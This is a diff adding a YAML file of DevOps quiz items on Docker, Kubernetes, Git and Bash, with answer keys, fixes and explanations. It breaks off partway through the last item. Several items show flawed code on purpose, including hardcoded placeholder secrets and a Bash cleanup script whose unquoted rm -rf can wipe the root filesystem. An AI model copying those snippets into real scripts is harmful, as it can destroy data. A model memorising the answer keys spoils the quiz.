@@ -1,0 +1,1481 @@
+field: DevOps
+topics:
+  Docker:
+  - id: docker-cache
+    type: line
+    level: 2
+    prompt: Rebuild fast when only app code changes
+    code: |
+      FROM ruby:3.4
+      WORKDIR /app
+      COPY . .
+      RUN bundle install
+      CMD ["bin/rails", "server"]
+    bug_line: 3
+    fix: 'COPY Gemfile Gemfile.lock ./  # then RUN bundle install, then COPY . .'
+    why: Copying everything first means any code change invalidates the cache, so gems reinstall every build. Copy the lockfile, install, then copy the code.
+  - id: docker-bind
+    type: choice
+    level: 2
+    prompt: The container runs, but curl localhost:3000 from your machine fails. What is wrong?
+    code: |
+      $ docker run -p 3000:3000 app
+      Listening on http://127.0.0.1:3000
+    options:
+    - The server binds 127.0.0.1 inside the container, so bind 0.0.0.0
+    - Docker blocks port 3000
+    - curl needs sudo
+    - The image is too big
+    answers:
+    - A
+    why: 127.0.0.1 inside a container is the container itself. Published ports reach it only if the server listens on all interfaces.
+  - id: docker-wrong
+    type: choice
+    level: 2
+    prompt: Select every statement that is WRONG.
+    options:
+    - Each RUN line creates a new layer
+    - A file deleted in a later layer still takes space in the image
+    - docker stop deletes the container
+    - ENV is a safe place for passwords
+    answers:
+    - C
+    - D
+    why: stop only stops it, docker rm deletes it. ENV values are visible in the image and docker inspect. Use secrets.
+  - id: docker-latest-tag
+    type: line
+    level: 1
+    prompt: Make the image build the same way every time
+    code: |
+      FROM node:latest
+      WORKDIR /app
+      COPY . .
+      RUN npm ci
+      CMD ["node", "server.js"]
+    bug_line: 1
+    fix: FROM node:22-slim
+    why: latest moves to a new version without warning, so the same Dockerfile builds something different next month.
+  - id: docker-entrypoint-args
+    type: choice
+    level: 2
+    prompt: The image has ENTRYPOINT ["app"]. What runs for docker run img --help?
+    options:
+    - app --help
+    - "--help on its own"
+    - A shell
+    - app, ignoring --help
+    answers:
+    - A
+    why: Arguments after the image name are appended to ENTRYPOINT. With CMD alone they would replace it.
+  - id: docker-env-secret
+    type: line
+    level: 2
+    prompt: Keep the API key out of the image
+    code: |
+      FROM python:3.12-slim
+      COPY . /app
+      ENV API_KEY=sk_live_123
+      CMD ["python", "/app/main.py"]
+    bug_line: 3
+    fix: Remove it and pass it at run time, docker run -e API_KEY=... or a secret
+    why: ENV is saved in the image. Anyone who can pull it can read the key with docker inspect.
+  - id: docker-ps-all
+    type: choice
+    level: 1
+    prompt: What does docker ps -a show?
+    options:
+    - All containers, including stopped ones
+    - Only running containers
+    - All images
+    - All networks
+    answers:
+    - A
+    why: Without -a you only see running containers.
+  - id: docker-apt-update-layer
+    type: line
+    level: 2
+    prompt: Install curl from a fresh package list
+    code: |
+      FROM debian:bookworm-slim
+      RUN apt-get update
+      RUN apt-get install -y curl
+      COPY healthcheck.sh /usr/local/bin/
+      CMD ["healthcheck.sh"]
+    bug_line: 2
+    fix: RUN apt-get update && apt-get install -y curl && rm -rf /var/lib/apt/lists/*
+    why: The update layer is cached on its own, so later builds install from an old package list.
+  - id: docker-volume
+    type: choice
+    level: 1
+    prompt: A database runs in a container. What keeps its data after docker rm?
+    options:
+    - A volume mounted at its data folder
+    - docker commit
+    - A bigger container
+    - The restart always policy
+    answers:
+    - A
+    why: The container's own filesystem is deleted with it. A volume lives on its own.
+  - id: docker-dockerignore
+    type: choice
+    level: 2
+    prompt: Why add a .dockerignore file?
+    options:
+    - It keeps node_modules, .git and local secrets out of the build
+    - It makes containers start faster
+    - It hides files from docker ps
+    - It is needed for multi-stage builds
+    answers:
+    - A
+    why: COPY . . sends the whole folder to the build. That is slow and can bake .env files into the image.
+  - id: docker-shell-form-signals
+    type: line
+    level: 3
+    prompt: docker stop takes 10 seconds, then the app is killed without cleaning up
+    code: |
+      FROM node:22-slim
+      WORKDIR /app
+      COPY . .
+      CMD npm start
+    bug_line: 4
+    fix: CMD ["node", "server.js"]
+    why: The shell form runs under /bin/sh, which doesn't pass SIGTERM to the app, so Docker gives up and kills it.
+  - id: docker-multi-stage
+    type: choice
+    level: 2
+    prompt: What does a multi-stage build give you?
+    options:
+    - A final image with only what runs, without compilers and build tools
+    - Faster containers at runtime
+    - Several containers from one image
+    - Builds that ignore the cache
+    answers:
+    - A
+    why: You build in one stage and copy the output into a small runtime stage.
+  - id: docker-compose-dns
+    type: choice
+    level: 2
+    prompt: In docker compose, how does the web service reach the db service on port 5432?
+    options:
+    - db:5432
+    - localhost:5432
+    - 127.0.0.1:5432
+    - Only through the host's IP
+    answers:
+    - A
+    why: Compose puts services on one network and each service name works as a host name. localhost is the container itself.
+  - id: docker-user-root
+    type: line
+    level: 1
+    prompt: Run the app without root
+    code: |
+      FROM node:22-slim
+      WORKDIR /app
+      COPY --chown=node . .
+      USER root
+      CMD ["node", "server.js"]
+    bug_line: 4
+    fix: USER node
+    why: If the app is compromised, root inside the container makes breaking out much easier.
+  - id: docker-port-mapping
+    type: choice
+    level: 1
+    prompt: What does -p 8080:3000 do?
+    options:
+    - Port 8080 on your machine goes to port 3000 in the container
+    - Port 3000 on your machine goes to port 8080 in the container
+    - The app listens on both ports
+    - It limits the container to ports 3000 to 8080
+    answers:
+    - A
+    why: The format is host:container.
+  - id: docker-compose-detached
+    type: choice
+    level: 1
+    prompt: What does -d do in docker compose up -d?
+    options:
+    - Runs the containers in the background
+    - Deletes old containers first
+    - Turns on debug logs
+    - Builds the images again
+    answers:
+    - A
+    why: Detached mode gives you the terminal back. Use docker compose logs -f to watch the output.
+  - id: docker-compose-depends-on
+    type: choice
+    level: 2
+    prompt: In docker compose, what does depends_on wait for by default?
+    options:
+    - Only for the other container to start, not for it to be ready
+    - For the other service's health check to pass
+    - For the other service to open its port
+    - Nothing, it only sets the start order in the logs
+    answers:
+    - A
+    why: A database can take seconds to accept connections after it starts. Add a healthcheck and use condition service_healthy.
+  - id: docker-run-cd
+    type: line
+    level: 2
+    prompt: Build the app inside src
+    code: |
+      FROM node:22-alpine
+      WORKDIR /app
+      COPY . .
+      RUN cd src
+      RUN npm ci && npm run build
+    bug_line: 4
+    fix: WORKDIR /app/src
+    why: Each RUN starts a new shell, so cd only lasts for that one line. Use WORKDIR, or cd in the same RUN.
+  - id: docker-secret-in-layer
+    type: line
+    level: 3
+    prompt: Use a token to download dependencies, then remove it
+    code: |
+      FROM alpine:3.20
+      COPY token.txt /tmp/token.txt
+      RUN fetch-deps --token-file /tmp/token.txt
+      RUN rm /tmp/token.txt
+      CMD ["app"]
+    bug_line: 2
+    fix: RUN --mount=type=secret,id=token fetch-deps --token-file /run/secrets/token
+    why: The rm only hides the file in a later layer. It is still inside the COPY layer, and anyone with the image can pull it out. A secret mount never lands in a layer.
+  - id: docker-localhost
+    type: choice
+    level: 2
+    prompt: The app in a container connects to localhost:5432, but Postgres runs on your machine. Why does it fail?
+    options:
+    - localhost is the container itself, not your machine
+    - Postgres doesn't allow Docker
+    - Port 5432 is blocked in all containers
+    - The container needs root
+    answers:
+    - A
+    why: Use host.docker.internal, which on Linux needs --add-host=host.docker.internal:host-gateway, or run both in the same compose project.
+  - id: docker-init
+    type: choice
+    level: 3
+    prompt: Why run a container with --init?
+    options:
+    - Your app is PID 1, which doesn't reap zombie processes or get default signal handling
+    - It makes the image smaller
+    - It runs the Dockerfile again
+    - It resets the container's file system
+    answers:
+    - A
+    why: --init puts a tiny init process in front of your app to forward signals and clean up child processes.
+  - id: docker-build-context
+    type: choice
+    level: 1
+    prompt: What does the dot in docker build -t web . mean?
+    options:
+    - Use the current folder as the build context
+    - Tag the image as the latest version
+    - Build every Dockerfile found
+    - Push the image when done
+    answers:
+    - A
+    why: The context is the folder Docker can COPY from. Anything outside it isn't available to the build.
+  - id: docker-exec-shell
+    type: choice
+    level: 1
+    prompt: How do you open a shell in the running container named web?
+    options:
+    - docker exec -it web sh
+    - docker run -it web sh
+    - docker attach web sh
+    - docker start -i web
+    answers:
+    - A
+    why: exec runs a new process in a running container. docker run would start a new container from an image.
+  - id: docker-wrong-arch
+    type: choice
+    level: 3
+    prompt: An image built on an Apple Silicon Mac fails on an x86 server with "exec format error". Why?
+    options:
+    - It was built for arm64, and the server needs amd64
+    - The server's Docker version is too old
+    - The image is too big
+    - The entrypoint file uses Windows line endings
+    answers:
+    - A
+    why: Build for the server's platform with docker buildx build --platform linux/amd64, or build a multi-platform image.
+  Kubernetes:
+  - id: k8s-crashloop
+    type: choice
+    level: 2
+    prompt: A pod is in CrashLoopBackOff. What do you run first?
+    options:
+    - kubectl logs <pod> --previous
+    - kubectl delete deployment
+    - kubectl scale --replicas=0
+    - Restart the node
+    answers:
+    - A
+    why: The container already restarted, so the useful output is from the run that crashed. --previous shows it.
+  - id: k8s-probes
+    type: choice
+    level: 3
+    prompt: Which probe takes a pod out of Service traffic without restarting it?
+    options:
+    - readinessProbe
+    - livenessProbe
+    - startupProbe
+    - None of them
+    answers:
+    - A
+    why: Failing readiness removes the pod from endpoints. Failing liveness kills and restarts the container.
+  - id: k8s-memory-units
+    type: line
+    level: 2
+    prompt: Limit the container to 512 MB of memory
+    code: |
+      resources:
+        limits:
+          memory: "512m"
+          cpu: "500m"
+    bug_line: 3
+    fix: 'memory: "512Mi"'
+    why: For memory, m means milli, so 512m is half a byte and the pod cannot start. Use Mi or M. For CPU, 500m means half a core, which is right.
+  - id: k8s-pod
+    type: choice
+    level: 1
+    prompt: What is the smallest thing Kubernetes schedules?
+    options:
+    - A Pod
+    - A container
+    - A Node
+    - A Deployment
+    answers:
+    - A
+    why: A Pod holds one or more containers that share a network and storage.
+  - id: k8s-selector-mismatch
+    type: line
+    level: 2
+    prompt: The Service has no endpoints. Find the mismatch.
+    code: |
+      # Deployment pod template
+      labels:
+        app: web
+      # Service
+      selector:
+        app: frontend
+    bug_line: 6
+    fix: "app: web"
+    why: A Service sends traffic to pods whose labels match its selector. Nothing matches, so every request fails.
+  - id: k8s-pending-cpu
+    type: choice
+    level: 2
+    prompt: A pod stays Pending and describe says Insufficient cpu. Why?
+    options:
+    - Its CPU request is more than any node has free
+    - The app uses too much CPU
+    - The image is too big
+    - The liveness probe failed
+    answers:
+    - A
+    why: The scheduler places pods by their requests. Lower the request or add nodes.
+  - id: k8s-image-pull
+    type: choice
+    level: 1
+    prompt: What does ImagePullBackOff usually mean?
+    options:
+    - The image name or tag is wrong, or a pull secret is missing
+    - The app crashed after starting
+    - The node is out of memory
+    - The Service is misconfigured
+    answers:
+    - A
+    why: Kubernetes couldn't download the image. kubectl describe pod shows the exact error.
+  - id: k8s-plain-secret
+    type: line
+    level: 2
+    prompt: Give the app its database password
+    code: |
+      containers:
+      - name: api
+        image: shop/api:1.4.2
+        env:
+        - name: DB_PASSWORD
+          value: hunter2
+    bug_line: 6
+    fix: Use valueFrom.secretKeyRef pointing at a Secret
+    why: A plain value is saved in git and shows up in kubectl get output.
+  - id: k8s-secret-encoding
+    type: choice
+    level: 3
+    prompt: Are Kubernetes Secrets encrypted by default?
+    options:
+    - No, they are base64 encoded, so turn on encryption at rest
+    - Yes, with AES
+    - Yes, but only in managed clusters
+    - They are hashed and can't be read back
+    answers:
+    - A
+    why: base64 is not encryption. Anyone who can read the Secret or etcd can read the value.
+  - id: k8s-rollout-undo
+    type: choice
+    level: 2
+    prompt: The new release is broken. What is the quickest way back?
+    options:
+    - kubectl rollout undo deployment/web
+    - kubectl delete deployment web
+    - kubectl scale deployment web --replicas=0
+    - Delete the pods one by one
+    answers:
+    - A
+    why: rollout undo goes back to the previous ReplicaSet with a normal rolling update.
+  - id: k8s-max-unavailable
+    type: line
+    level: 3
+    prompt: Roll out a new version without downtime
+    code: |
+      strategy:
+        type: RollingUpdate
+        rollingUpdate:
+          maxUnavailable: 100%
+          maxSurge: 0
+    bug_line: 4
+    fix: "maxUnavailable: 0 and maxSurge: 1"
+    why: 100% lets Kubernetes stop every old pod before any new pod is ready.
+  - id: k8s-deployment
+    type: choice
+    level: 1
+    prompt: Which object keeps 3 copies of a pod running and rolls out new versions?
+    options:
+    - Deployment
+    - Service
+    - ConfigMap
+    - Ingress
+    answers:
+    - A
+    why: A Deployment manages ReplicaSets, which keep the pod count right.
+  - id: k8s-oomkilled
+    type: choice
+    level: 2
+    prompt: A pod restarts with reason OOMKilled. What happened?
+    options:
+    - The container used more memory than its limit
+    - The node ran out of disk
+    - The liveness probe failed
+    - The image could not be pulled
+    answers:
+    - A
+    why: Over its memory limit the container is killed. Fix the leak or raise the limit.
+  - id: k8s-cpu-throttle
+    type: choice
+    level: 3
+    prompt: A container keeps hitting its CPU limit. What happens?
+    options:
+    - It is slowed down, not killed
+    - It is killed with OOMKilled
+    - The pod moves to another node
+    - Kubernetes raises the limit
+    answers:
+    - A
+    why: CPU can be shared out over time, so the container is throttled. Memory can't, which is why memory gets killed.
+  - id: k8s-namespace
+    type: choice
+    level: 1
+    prompt: The app is running, but kubectl get pods shows nothing. What is most likely?
+    options:
+    - The pods are in another namespace
+    - The pods are hidden until they are ready
+    - kubectl needs sudo
+    - The cluster is down
+    answers:
+    - A
+    why: kubectl shows the default namespace. Use -n name or -A for all of them.
+  - id: k8s-configmap-env
+    type: choice
+    level: 3
+    prompt: You change a ConfigMap used as environment variables. When do running pods see it?
+    options:
+    - Only after they restart
+    - Within a minute
+    - Right away
+    - Never, you need a new ConfigMap
+    answers:
+    - A
+    why: Environment variables are read when the container starts. Restart with kubectl rollout restart.
+  - id: k8s-same-tag-cached
+    type: choice
+    level: 2
+    prompt: You push new code under the same image tag v1 and restart the pods, but they run the old code. Why?
+    options:
+    - Nodes reuse the v1 image they already pulled
+    - Kubernetes caches the code in etcd
+    - Restarting pods never changes the code
+    - The Service still points at the old pods
+    answers:
+    - A
+    why: For a tag other than latest, the default pull policy is IfNotPresent. Give each build a new tag, or deploy by digest.
+  - id: k8s-requests
+    type: choice
+    level: 1
+    prompt: What does resources.requests set for a container?
+    options:
+    - What the scheduler reserves for it on a node
+    - The most it may ever use
+    - How many copies to run
+    - How fast it may start
+    answers:
+    - A
+    why: Requests decide where a pod fits. Limits set the ceiling it can't go past.
+  - id: k8s-target-port
+    type: line
+    level: 2
+    prompt: The Service gets traffic, but every request is refused
+    code: |
+      # container listens on 8080
+      ports:
+      - containerPort: 8080
+      # Service
+      ports:
+      - port: 80
+        targetPort: 80
+    bug_line: 7
+    fix: 'targetPort: 8080'
+    why: targetPort is the port on the pod and must match the port the app listens on. port is what clients of the Service use.
+  - id: k8s-startup-probe
+    type: choice
+    level: 3
+    prompt: A slow-starting app is killed by its liveness probe before it finishes booting. What is the right fix?
+    options:
+    - Add a startupProbe that holds off the liveness probe until the app is up
+    - Remove all probes
+    - Lower the memory limit
+    - Add more replicas
+    answers:
+    - A
+    why: Liveness checks only begin once the startup probe passes, so a slow boot no longer counts as a crash.
+  - id: k8s-hpa
+    type: choice
+    level: 2
+    prompt: Which object adds pods when CPU use goes up?
+    options:
+    - HorizontalPodAutoscaler
+    - ReplicaSet
+    - PodDisruptionBudget
+    - DaemonSet
+    answers:
+    - A
+    why: The HPA compares usage to the pods' CPU requests, so requests must be set, and metrics-server must be running.
+  - id: k8s-statefulset
+    type: choice
+    level: 3
+    prompt: Which object gives each pod a stable name and its own volume, like db-0 and db-1?
+    options:
+    - StatefulSet
+    - Deployment
+    - DaemonSet
+    - Job
+    answers:
+    - A
+    why: Databases need to keep their identity and data across restarts. Deployment pods are interchangeable.
+  - id: k8s-pdb
+    type: choice
+    level: 3
+    prompt: A node upgrade drains nodes and takes down all 3 replicas at once. What prevents that?
+    options:
+    - A PodDisruptionBudget
+    - A liveness probe
+    - A higher CPU request
+    - A NetworkPolicy
+    answers:
+    - A
+    why: With minAvailable set, a drain waits until it can evict a pod without dropping below that number.
+  - id: k8s-ingress
+    type: choice
+    level: 1
+    prompt: Which object routes example.com/api to one Service and example.com to another?
+    options:
+    - Ingress
+    - ConfigMap
+    - Secret
+    - PersistentVolume
+    answers:
+    - A
+    why: An Ingress, or the newer Gateway API, routes HTTP by host and path. It needs an ingress controller running in the cluster.
+  Git:
+  - id: git-undo-commit
+    type: choice
+    level: 1
+    prompt: Undo the last commit but keep its changes staged.
+    options:
+    - git reset --soft HEAD~1
+    - git reset --hard HEAD~1
+    - git revert HEAD
+    - git checkout HEAD~1
+    answers:
+    - A
+    why: --soft moves the branch back and keeps everything staged. --hard throws the changes away.
+  - id: git-revert
+    type: choice
+    level: 2
+    prompt: A bad commit is already on the shared main branch. What is the safe undo?
+    options:
+    - git revert <sha>
+    - git reset --hard <sha>~1 then git push -f
+    - git commit --amend
+    - Delete main
+    answers:
+    - A
+    why: revert adds a new commit that undoes the change, so nobody else's history is rewritten.
+  - id: git-bisect
+    type: choice
+    level: 2
+    prompt: Tests passed 200 commits ago and fail now. What finds the culprit fastest?
+    options:
+    - git bisect
+    - git blame on every file
+    - git log -p
+    - git stash
+    answers:
+    - A
+    why: bisect binary-searches history, so 200 commits take about 8 test runs.
+  - id: git-diff
+    type: choice
+    level: 1
+    prompt: Which command shows changes you haven't staged yet?
+    options:
+    - git diff
+    - git diff --staged
+    - git log -p
+    - git show
+    answers:
+    - A
+    why: git diff compares your files with the staging area. --staged compares the staging area with the last commit.
+  - id: git-amend
+    type: choice
+    level: 1
+    prompt: Fix a typo in the last commit message. It isn't pushed yet.
+    options:
+    - git commit --amend
+    - git revert HEAD
+    - git reset --hard HEAD~1
+    - git rebase main
+    answers:
+    - A
+    why: amend replaces the last commit. Avoid it after pushing, because it rewrites history.
+  - id: git-push-rejected
+    type: choice
+    level: 2
+    prompt: Your push is rejected because a teammate pushed first. What is the safe next step?
+    options:
+    - git pull --rebase, then push
+    - git push --force
+    - Delete the branch and push again
+    - git reset --hard origin/main, then push
+    answers:
+    - A
+    why: Get their commits first and put yours on top. Force pushing deletes their work.
+  - id: git-force-with-lease
+    type: choice
+    level: 3
+    prompt: What does --force-with-lease add to a force push?
+    options:
+    - It refuses if the remote has commits you haven't seen
+    - It asks the teammates first
+    - It makes a backup branch
+    - Nothing, it is an alias
+    answers:
+    - A
+    why: It only overwrites the remote if it is still where you last fetched it.
+  - id: git-rm-cached
+    type: choice
+    level: 2
+    prompt: You committed .env by mistake. Stop tracking it but keep the file on disk.
+    options:
+    - git rm --cached .env, then add it to .gitignore
+    - git rm .env
+    - Just add it to .gitignore
+    - git reset .env
+    answers:
+    - A
+    why: .gitignore doesn't affect files git already tracks. Rotate the secrets too, they are still in history.
+  - id: git-move-commit-to-branch
+    type: choice
+    level: 2
+    prompt: You made a commit on main instead of a feature branch. Nothing is pushed and your files are clean.
+    options:
+    - git branch feature, then git reset --hard HEAD~1 on main
+    - git revert HEAD on main
+    - git checkout -b feature, then delete main
+    - git stash
+    answers:
+    - A
+    why: The new branch keeps the commit, and the reset moves main back one commit.
+  - id: git-reflog
+    type: choice
+    level: 2
+    prompt: A git reset --hard lost your last commits. How do you find them?
+    options:
+    - git reflog
+    - git log
+    - git status
+    - They are gone
+    answers:
+    - A
+    why: reflog records where HEAD has been, so you can reset back to the old commit.
+  - id: git-cherry-pick
+    type: choice
+    level: 2
+    prompt: Copy one fix from another branch onto yours
+    options:
+    - git cherry-pick <sha>
+    - git merge other-branch
+    - git rebase other-branch
+    - git pull other-branch
+    answers:
+    - A
+    why: cherry-pick applies just that commit. merge and rebase bring the whole branch.
+  - id: git-stash
+    type: choice
+    level: 1
+    prompt: Put half-done work aside to fix something urgent
+    options:
+    - git stash
+    - git commit --amend
+    - git reset --hard
+    - git clean -fd
+    answers:
+    - A
+    why: stash saves your changes and cleans the working tree. git stash pop brings them back.
+  - id: git-rebase-shared
+    type: choice
+    level: 3
+    prompt: Why not rebase a branch teammates have already pulled?
+    options:
+    - Rebase makes new commits, so their copies no longer match
+    - Rebase deletes the branch
+    - Rebase only works on main
+    - Rebase can't handle conflicts
+    answers:
+    - A
+    why: Their next pull mixes the old and new commits. Merge shared branches, rebase your own.
+  - id: git-conflict-markers
+    type: choice
+    level: 2
+    prompt: In a merge conflict, what is between <<<<<<< HEAD and =======?
+    options:
+    - Your current branch's version
+    - The incoming branch's version
+    - The common ancestor
+    - Git's suggested fix
+    answers:
+    - A
+    why: HEAD is the branch you are on. The part after ======= comes from the branch you are merging in.
+  - id: git-restore
+    type: choice
+    level: 1
+    prompt: What does git restore app.rb do?
+    options:
+    - Throws away your unstaged changes to app.rb
+    - Brings back a deleted branch
+    - Undoes the last commit
+    - Unstages app.rb and keeps the changes
+    answers:
+    - A
+    why: The changes are gone for good. git restore --staged is the one that only unstages.
+  - id: git-gitignore-tracked
+    type: choice
+    level: 1
+    prompt: You added log/ to .gitignore, but changed logs still show in git status. Why?
+    options:
+    - The files were already tracked
+    - .gitignore needs a commit to take effect
+    - Folders can't be ignored
+    - .gitignore only works on the server
+    answers:
+    - A
+    why: Ignore rules only apply to untracked files. Remove them from the index with git rm --cached.
+  - id: git-ignore-folder-exception
+    type: line
+    level: 3
+    prompt: Ignore everything in logs/ except logs/.keep
+    code: |
+      node_modules/
+      logs/
+      !logs/.keep
+      .env
+    bug_line: 2
+    fix: logs/*
+    why: When a folder is ignored, Git never looks inside it, so the ! rule can't bring a file back. Ignore the folder's contents instead.
+  - id: git-fetch
+    type: choice
+    level: 1
+    prompt: What does git fetch do?
+    options:
+    - Downloads new commits from the remote without changing your branch or files
+    - Downloads and merges into your branch
+    - Uploads your commits
+    - Deletes branches that are gone on the remote
+    answers:
+    - A
+    why: Fetch is always safe. Look at the changes with git log origin/main, then merge or rebase when ready.
+  - id: git-detached-head
+    type: choice
+    level: 2
+    prompt: git status says "HEAD detached at a1b2c3d". What does that mean?
+    options:
+    - You checked out a commit, not a branch
+    - The repository is broken
+    - Your branch was deleted on the remote
+    - You are in the middle of a merge
+    answers:
+    - A
+    why: New commits here belong to no branch and are easy to lose. Run git switch -c new-name to keep them.
+  - id: git-squash-merge
+    type: choice
+    level: 2
+    prompt: What does a squash merge do with a feature branch's 12 commits?
+    options:
+    - Combines them into one new commit on the target branch
+    - Keeps all 12 and adds a merge commit
+    - Deletes them
+    - Replays all 12 on top of the target branch
+    answers:
+    - A
+    why: History stays tidy, but the branch's own commits are not part of the target branch, so delete the branch after merging.
+  - id: git-blame
+    type: choice
+    level: 1
+    prompt: Which command shows who last changed each line of a file?
+    options:
+    - git blame
+    - git log
+    - git show
+    - git status
+    answers:
+    - A
+    why: blame shows the commit, author and date for every line. Follow the commit to find out why it changed.
+  - id: git-clean
+    type: choice
+    level: 2
+    prompt: What does git clean -fd do?
+    options:
+    - Deletes untracked files and folders
+    - Throws away changes to tracked files
+    - Removes ignored files only
+    - Cleans up old commits
+    answers:
+    - A
+    why: Git can't bring those files back because it never stored them. Run git clean -n first to see what would go.
+  - id: git-secret-in-history
+    type: choice
+    level: 3
+    prompt: You pushed a password, then removed it in the next commit. Is it safe now?
+    options:
+    - No. It is still in the history, so change the password first
+    - Yes, the new commit deletes it
+    - Yes, once the branch is merged
+    - Yes, if the repository is private
+    answers:
+    - A
+    why: Anyone can check out the old commit. Treat the password as leaked, change it, then rewrite history with git filter-repo if needed.
+  - id: git-pull-rebase
+    type: choice
+    level: 2
+    prompt: What does git pull --rebase do?
+    options:
+    - Fetches, then replays your local commits on top of the remote branch
+    - Fetches, then makes a merge commit
+    - Overwrites your local commits with the remote ones
+    - Rebases the remote branch onto yours
+    answers:
+    - A
+    why: You get a straight history with no merge commit. Fix conflicts one commit at a time, then git rebase --continue.
+  Bash:
+  - id: bash-empty-var
+    type: line
+    level: 2
+    prompt: Empty the folder passed as the first argument
+    code: |
+      #!/bin/bash
+      dir=$1
+      echo "Cleaning $dir"
+      rm -rf $dir/*
+      echo "Done"
+    bug_line: 4
+    fix: 'rm -rf "${dir:?usage: clean.sh DIR}"/*'
+    why: If no argument is given, $dir is empty and this runs rm -rf /*. ${var:?} stops the script when it is empty, and quotes protect spaces.
+  - id: bash-ls-loop
+    type: choice
+    level: 2
+    prompt: This breaks on file names with spaces. What is the fix?
+    code: |
+      for f in $(ls *.log); do
+        gzip $f
+      done
+    options:
+    - for f in *.log; do gzip "$f"; done
+    - for f in $(ls -1 *.log); do gzip $f; done
+    - Use sudo
+    - Rename the files first
+    answers:
+    - A
+    why: $(ls) output is split on spaces. A glob gives whole file names, and quoting "$f" keeps them together.
+  - id: linux-disk-full
+    type: choice
+    level: 3
+    prompt: df says the disk is full, but du finds only half that much data. What is the likely cause?
+    options:
+    - A deleted file is still held open by a running process
+    - du is broken
+    - The disk is failing
+    - Hidden files are not counted by df
+    answers:
+    - A
+    why: Space is freed only when the last open handle closes. lsof +L1 lists deleted but open files. Restart or signal that process.
+  - id: bash-quote-variable
+    type: line
+    level: 1
+    prompt: Print the report
+    code: |
+      #!/usr/bin/env bash
+      file="my report.txt"
+      echo "Printing $file"
+      cat $file
+    bug_line: 4
+    fix: cat "$file"
+    why: Unquoted, the value splits on spaces and cat looks for two files, my and report.txt.
+  - id: bash-cd-unchecked
+    type: line
+    level: 2
+    prompt: Delete old releases
+    code: |
+      #!/usr/bin/env bash
+      cd /var/app/releases
+      rm -rf old
+      echo "cleaned"
+    bug_line: 2
+    fix: cd /var/app/releases || exit 1
+    why: If cd fails, the script keeps going and deletes old from whatever folder it started in.
+  - id: bash-exit-status
+    type: choice
+    level: 1
+    prompt: What does $? hold?
+    options:
+    - The exit status of the last command
+    - The process id of the script
+    - The number of arguments
+    - The last argument
+    answers:
+    - A
+    why: 0 means success. $$ is the process id and $# is the argument count.
+  - id: bash-who-listens
+    type: choice
+    level: 2
+    prompt: Which command shows the process listening on port 8080?
+    options:
+    - lsof -i :8080
+    - ps 8080
+    - kill -l 8080
+    - top -p 8080
+    answers:
+    - A
+    why: ss -ltnp | grep 8080 works too. ps -p and top -p take a process id, not a port.
+  - id: bash-test-greater
+    type: line
+    level: 2
+    prompt: Warn when count is over 10
+    code: |
+      count=$(ls | wc -l)
+      if [ "$count" > 10 ]; then
+        echo "too many"
+      fi
+    bug_line: 2
+    fix: if [ "$count" -gt 10 ]; then
+    why: Inside [ ], > is a redirect. It writes to a file named 10 and the test is always true.
+  - id: bash-chmod-644
+    type: choice
+    level: 2
+    prompt: What does chmod 644 file do?
+    options:
+    - Owner can read and write, everyone else can only read
+    - Everyone can read and write
+    - Owner can do everything, others nothing
+    - Makes it executable
+    answers:
+    - A
+    why: Each digit is read 4, write 2, execute 1, for owner, group and others.
+  - id: bash-pipefail
+    type: choice
+    level: 3
+    prompt: What does this print?
+    code: |
+      false | true
+      echo $?
+    options:
+    - "0"
+    - "1"
+    - "2"
+    - Nothing
+    answers:
+    - A
+    why: A pipeline returns the status of its last command. set -o pipefail makes any failure count.
+  - id: bash-assignment-spaces
+    type: line
+    level: 1
+    prompt: Store the environment name
+    code: |
+      #!/usr/bin/env bash
+      name = "deploy"
+      echo "Starting $name"
+      ./run.sh "$name"
+    bug_line: 2
+    fix: name="deploy"
+    why: With spaces, bash runs a command called name with two arguments.
+  - id: bash-tail-follow
+    type: choice
+    level: 1
+    prompt: Watch a log file while new lines are added
+    options:
+    - tail -f app.log
+    - cat app.log
+    - head -f app.log
+    - less app.log
+    answers:
+    - A
+    why: "-f keeps the file open and prints new lines as they arrive."
+  - id: bash-cron-path
+    type: choice
+    level: 3
+    prompt: A script works in your terminal but fails from cron. What is the most common reason?
+    options:
+    - Cron runs with a minimal PATH and environment
+    - Cron can't run bash scripts
+    - Cron runs as a different time zone
+    - Cron ignores the shebang
+    answers:
+    - A
+    why: Use full paths or set PATH in the crontab, and load any variables the script needs.
+  - id: bash-trap-cleanup
+    type: line
+    level: 3
+    prompt: Always delete the temp folder, even when do_work fails
+    code: |
+      set -e
+      tmp=$(mktemp -d)
+      do_work "$tmp"
+      rm -rf "$tmp"
+    bug_line: 4
+    fix: trap 'rm -rf "$tmp"' EXIT, right after mktemp
+    why: With set -e the script exits as soon as do_work fails, so the last line never runs. An EXIT trap always does.
+  - id: bash-stderr-redirect
+    type: choice
+    level: 1
+    prompt: What does 2>&1 do?
+    options:
+    - Sends errors to the same place as normal output
+    - Sends output to file 1
+    - Hides all errors
+    - Runs the command twice
+    answers:
+    - A
+    why: File descriptor 2 is stderr and 1 is stdout.
+  - id: bash-kill-term-first
+    type: choice
+    level: 2
+    prompt: A process is stuck. What do you try first?
+    options:
+    - kill PID, which sends SIGTERM
+    - kill -9 PID
+    - Reboot the server
+    - rm the binary
+    answers:
+    - A
+    why: SIGTERM lets the process clean up. Use -9 only when it won't stop, because it can leave a mess behind.
+  - id: bash-sort-same-file
+    type: line
+    level: 2
+    prompt: Sort names.txt in place
+    code: |
+      #!/usr/bin/env bash
+      set -euo pipefail
+      sort names.txt > names.txt
+      echo "sorted"
+    bug_line: 3
+    fix: sort -o names.txt names.txt
+    why: The shell empties names.txt for the > before sort starts, so sort reads an empty file and the names are gone.
+  - id: bash-set-e
+    type: choice
+    level: 2
+    prompt: What does set -e do?
+    options:
+    - Exits the script when a command fails
+    - Prints each command before running it
+    - Fails when an unset variable is used
+    - Exports every variable
+    answers:
+    - A
+    why: Without it, a script keeps going after a failure. set -x prints commands, and set -u catches unset variables.
+  - id: bash-single-quotes
+    type: choice
+    level: 1
+    prompt: What does this print?
+    code: |
+      name=Ana
+      echo 'Hi $name'
+    options:
+    - Hi $name
+    - Hi Ana
+    - Hi
+    - It raises an error
+    answers:
+    - A
+    why: Single quotes keep text exactly as written. Use double quotes, "Hi $name", to fill in variables.
+  - id: bash-grep-recursive
+    type: choice
+    level: 1
+    prompt: Which command finds every file under src that contains TODO?
+    options:
+    - grep -r TODO src
+    - find TODO src
+    - cat src | grep TODO
+    - ls src | grep TODO
+    answers:
+    - A
+    why: -r searches every file in the folder. Add -n for line numbers, or -l for just the file names.
+  - id: bash-find-old-logs
+    type: choice
+    level: 2
+    prompt: Delete .log files older than 7 days under /var/log/app
+    options:
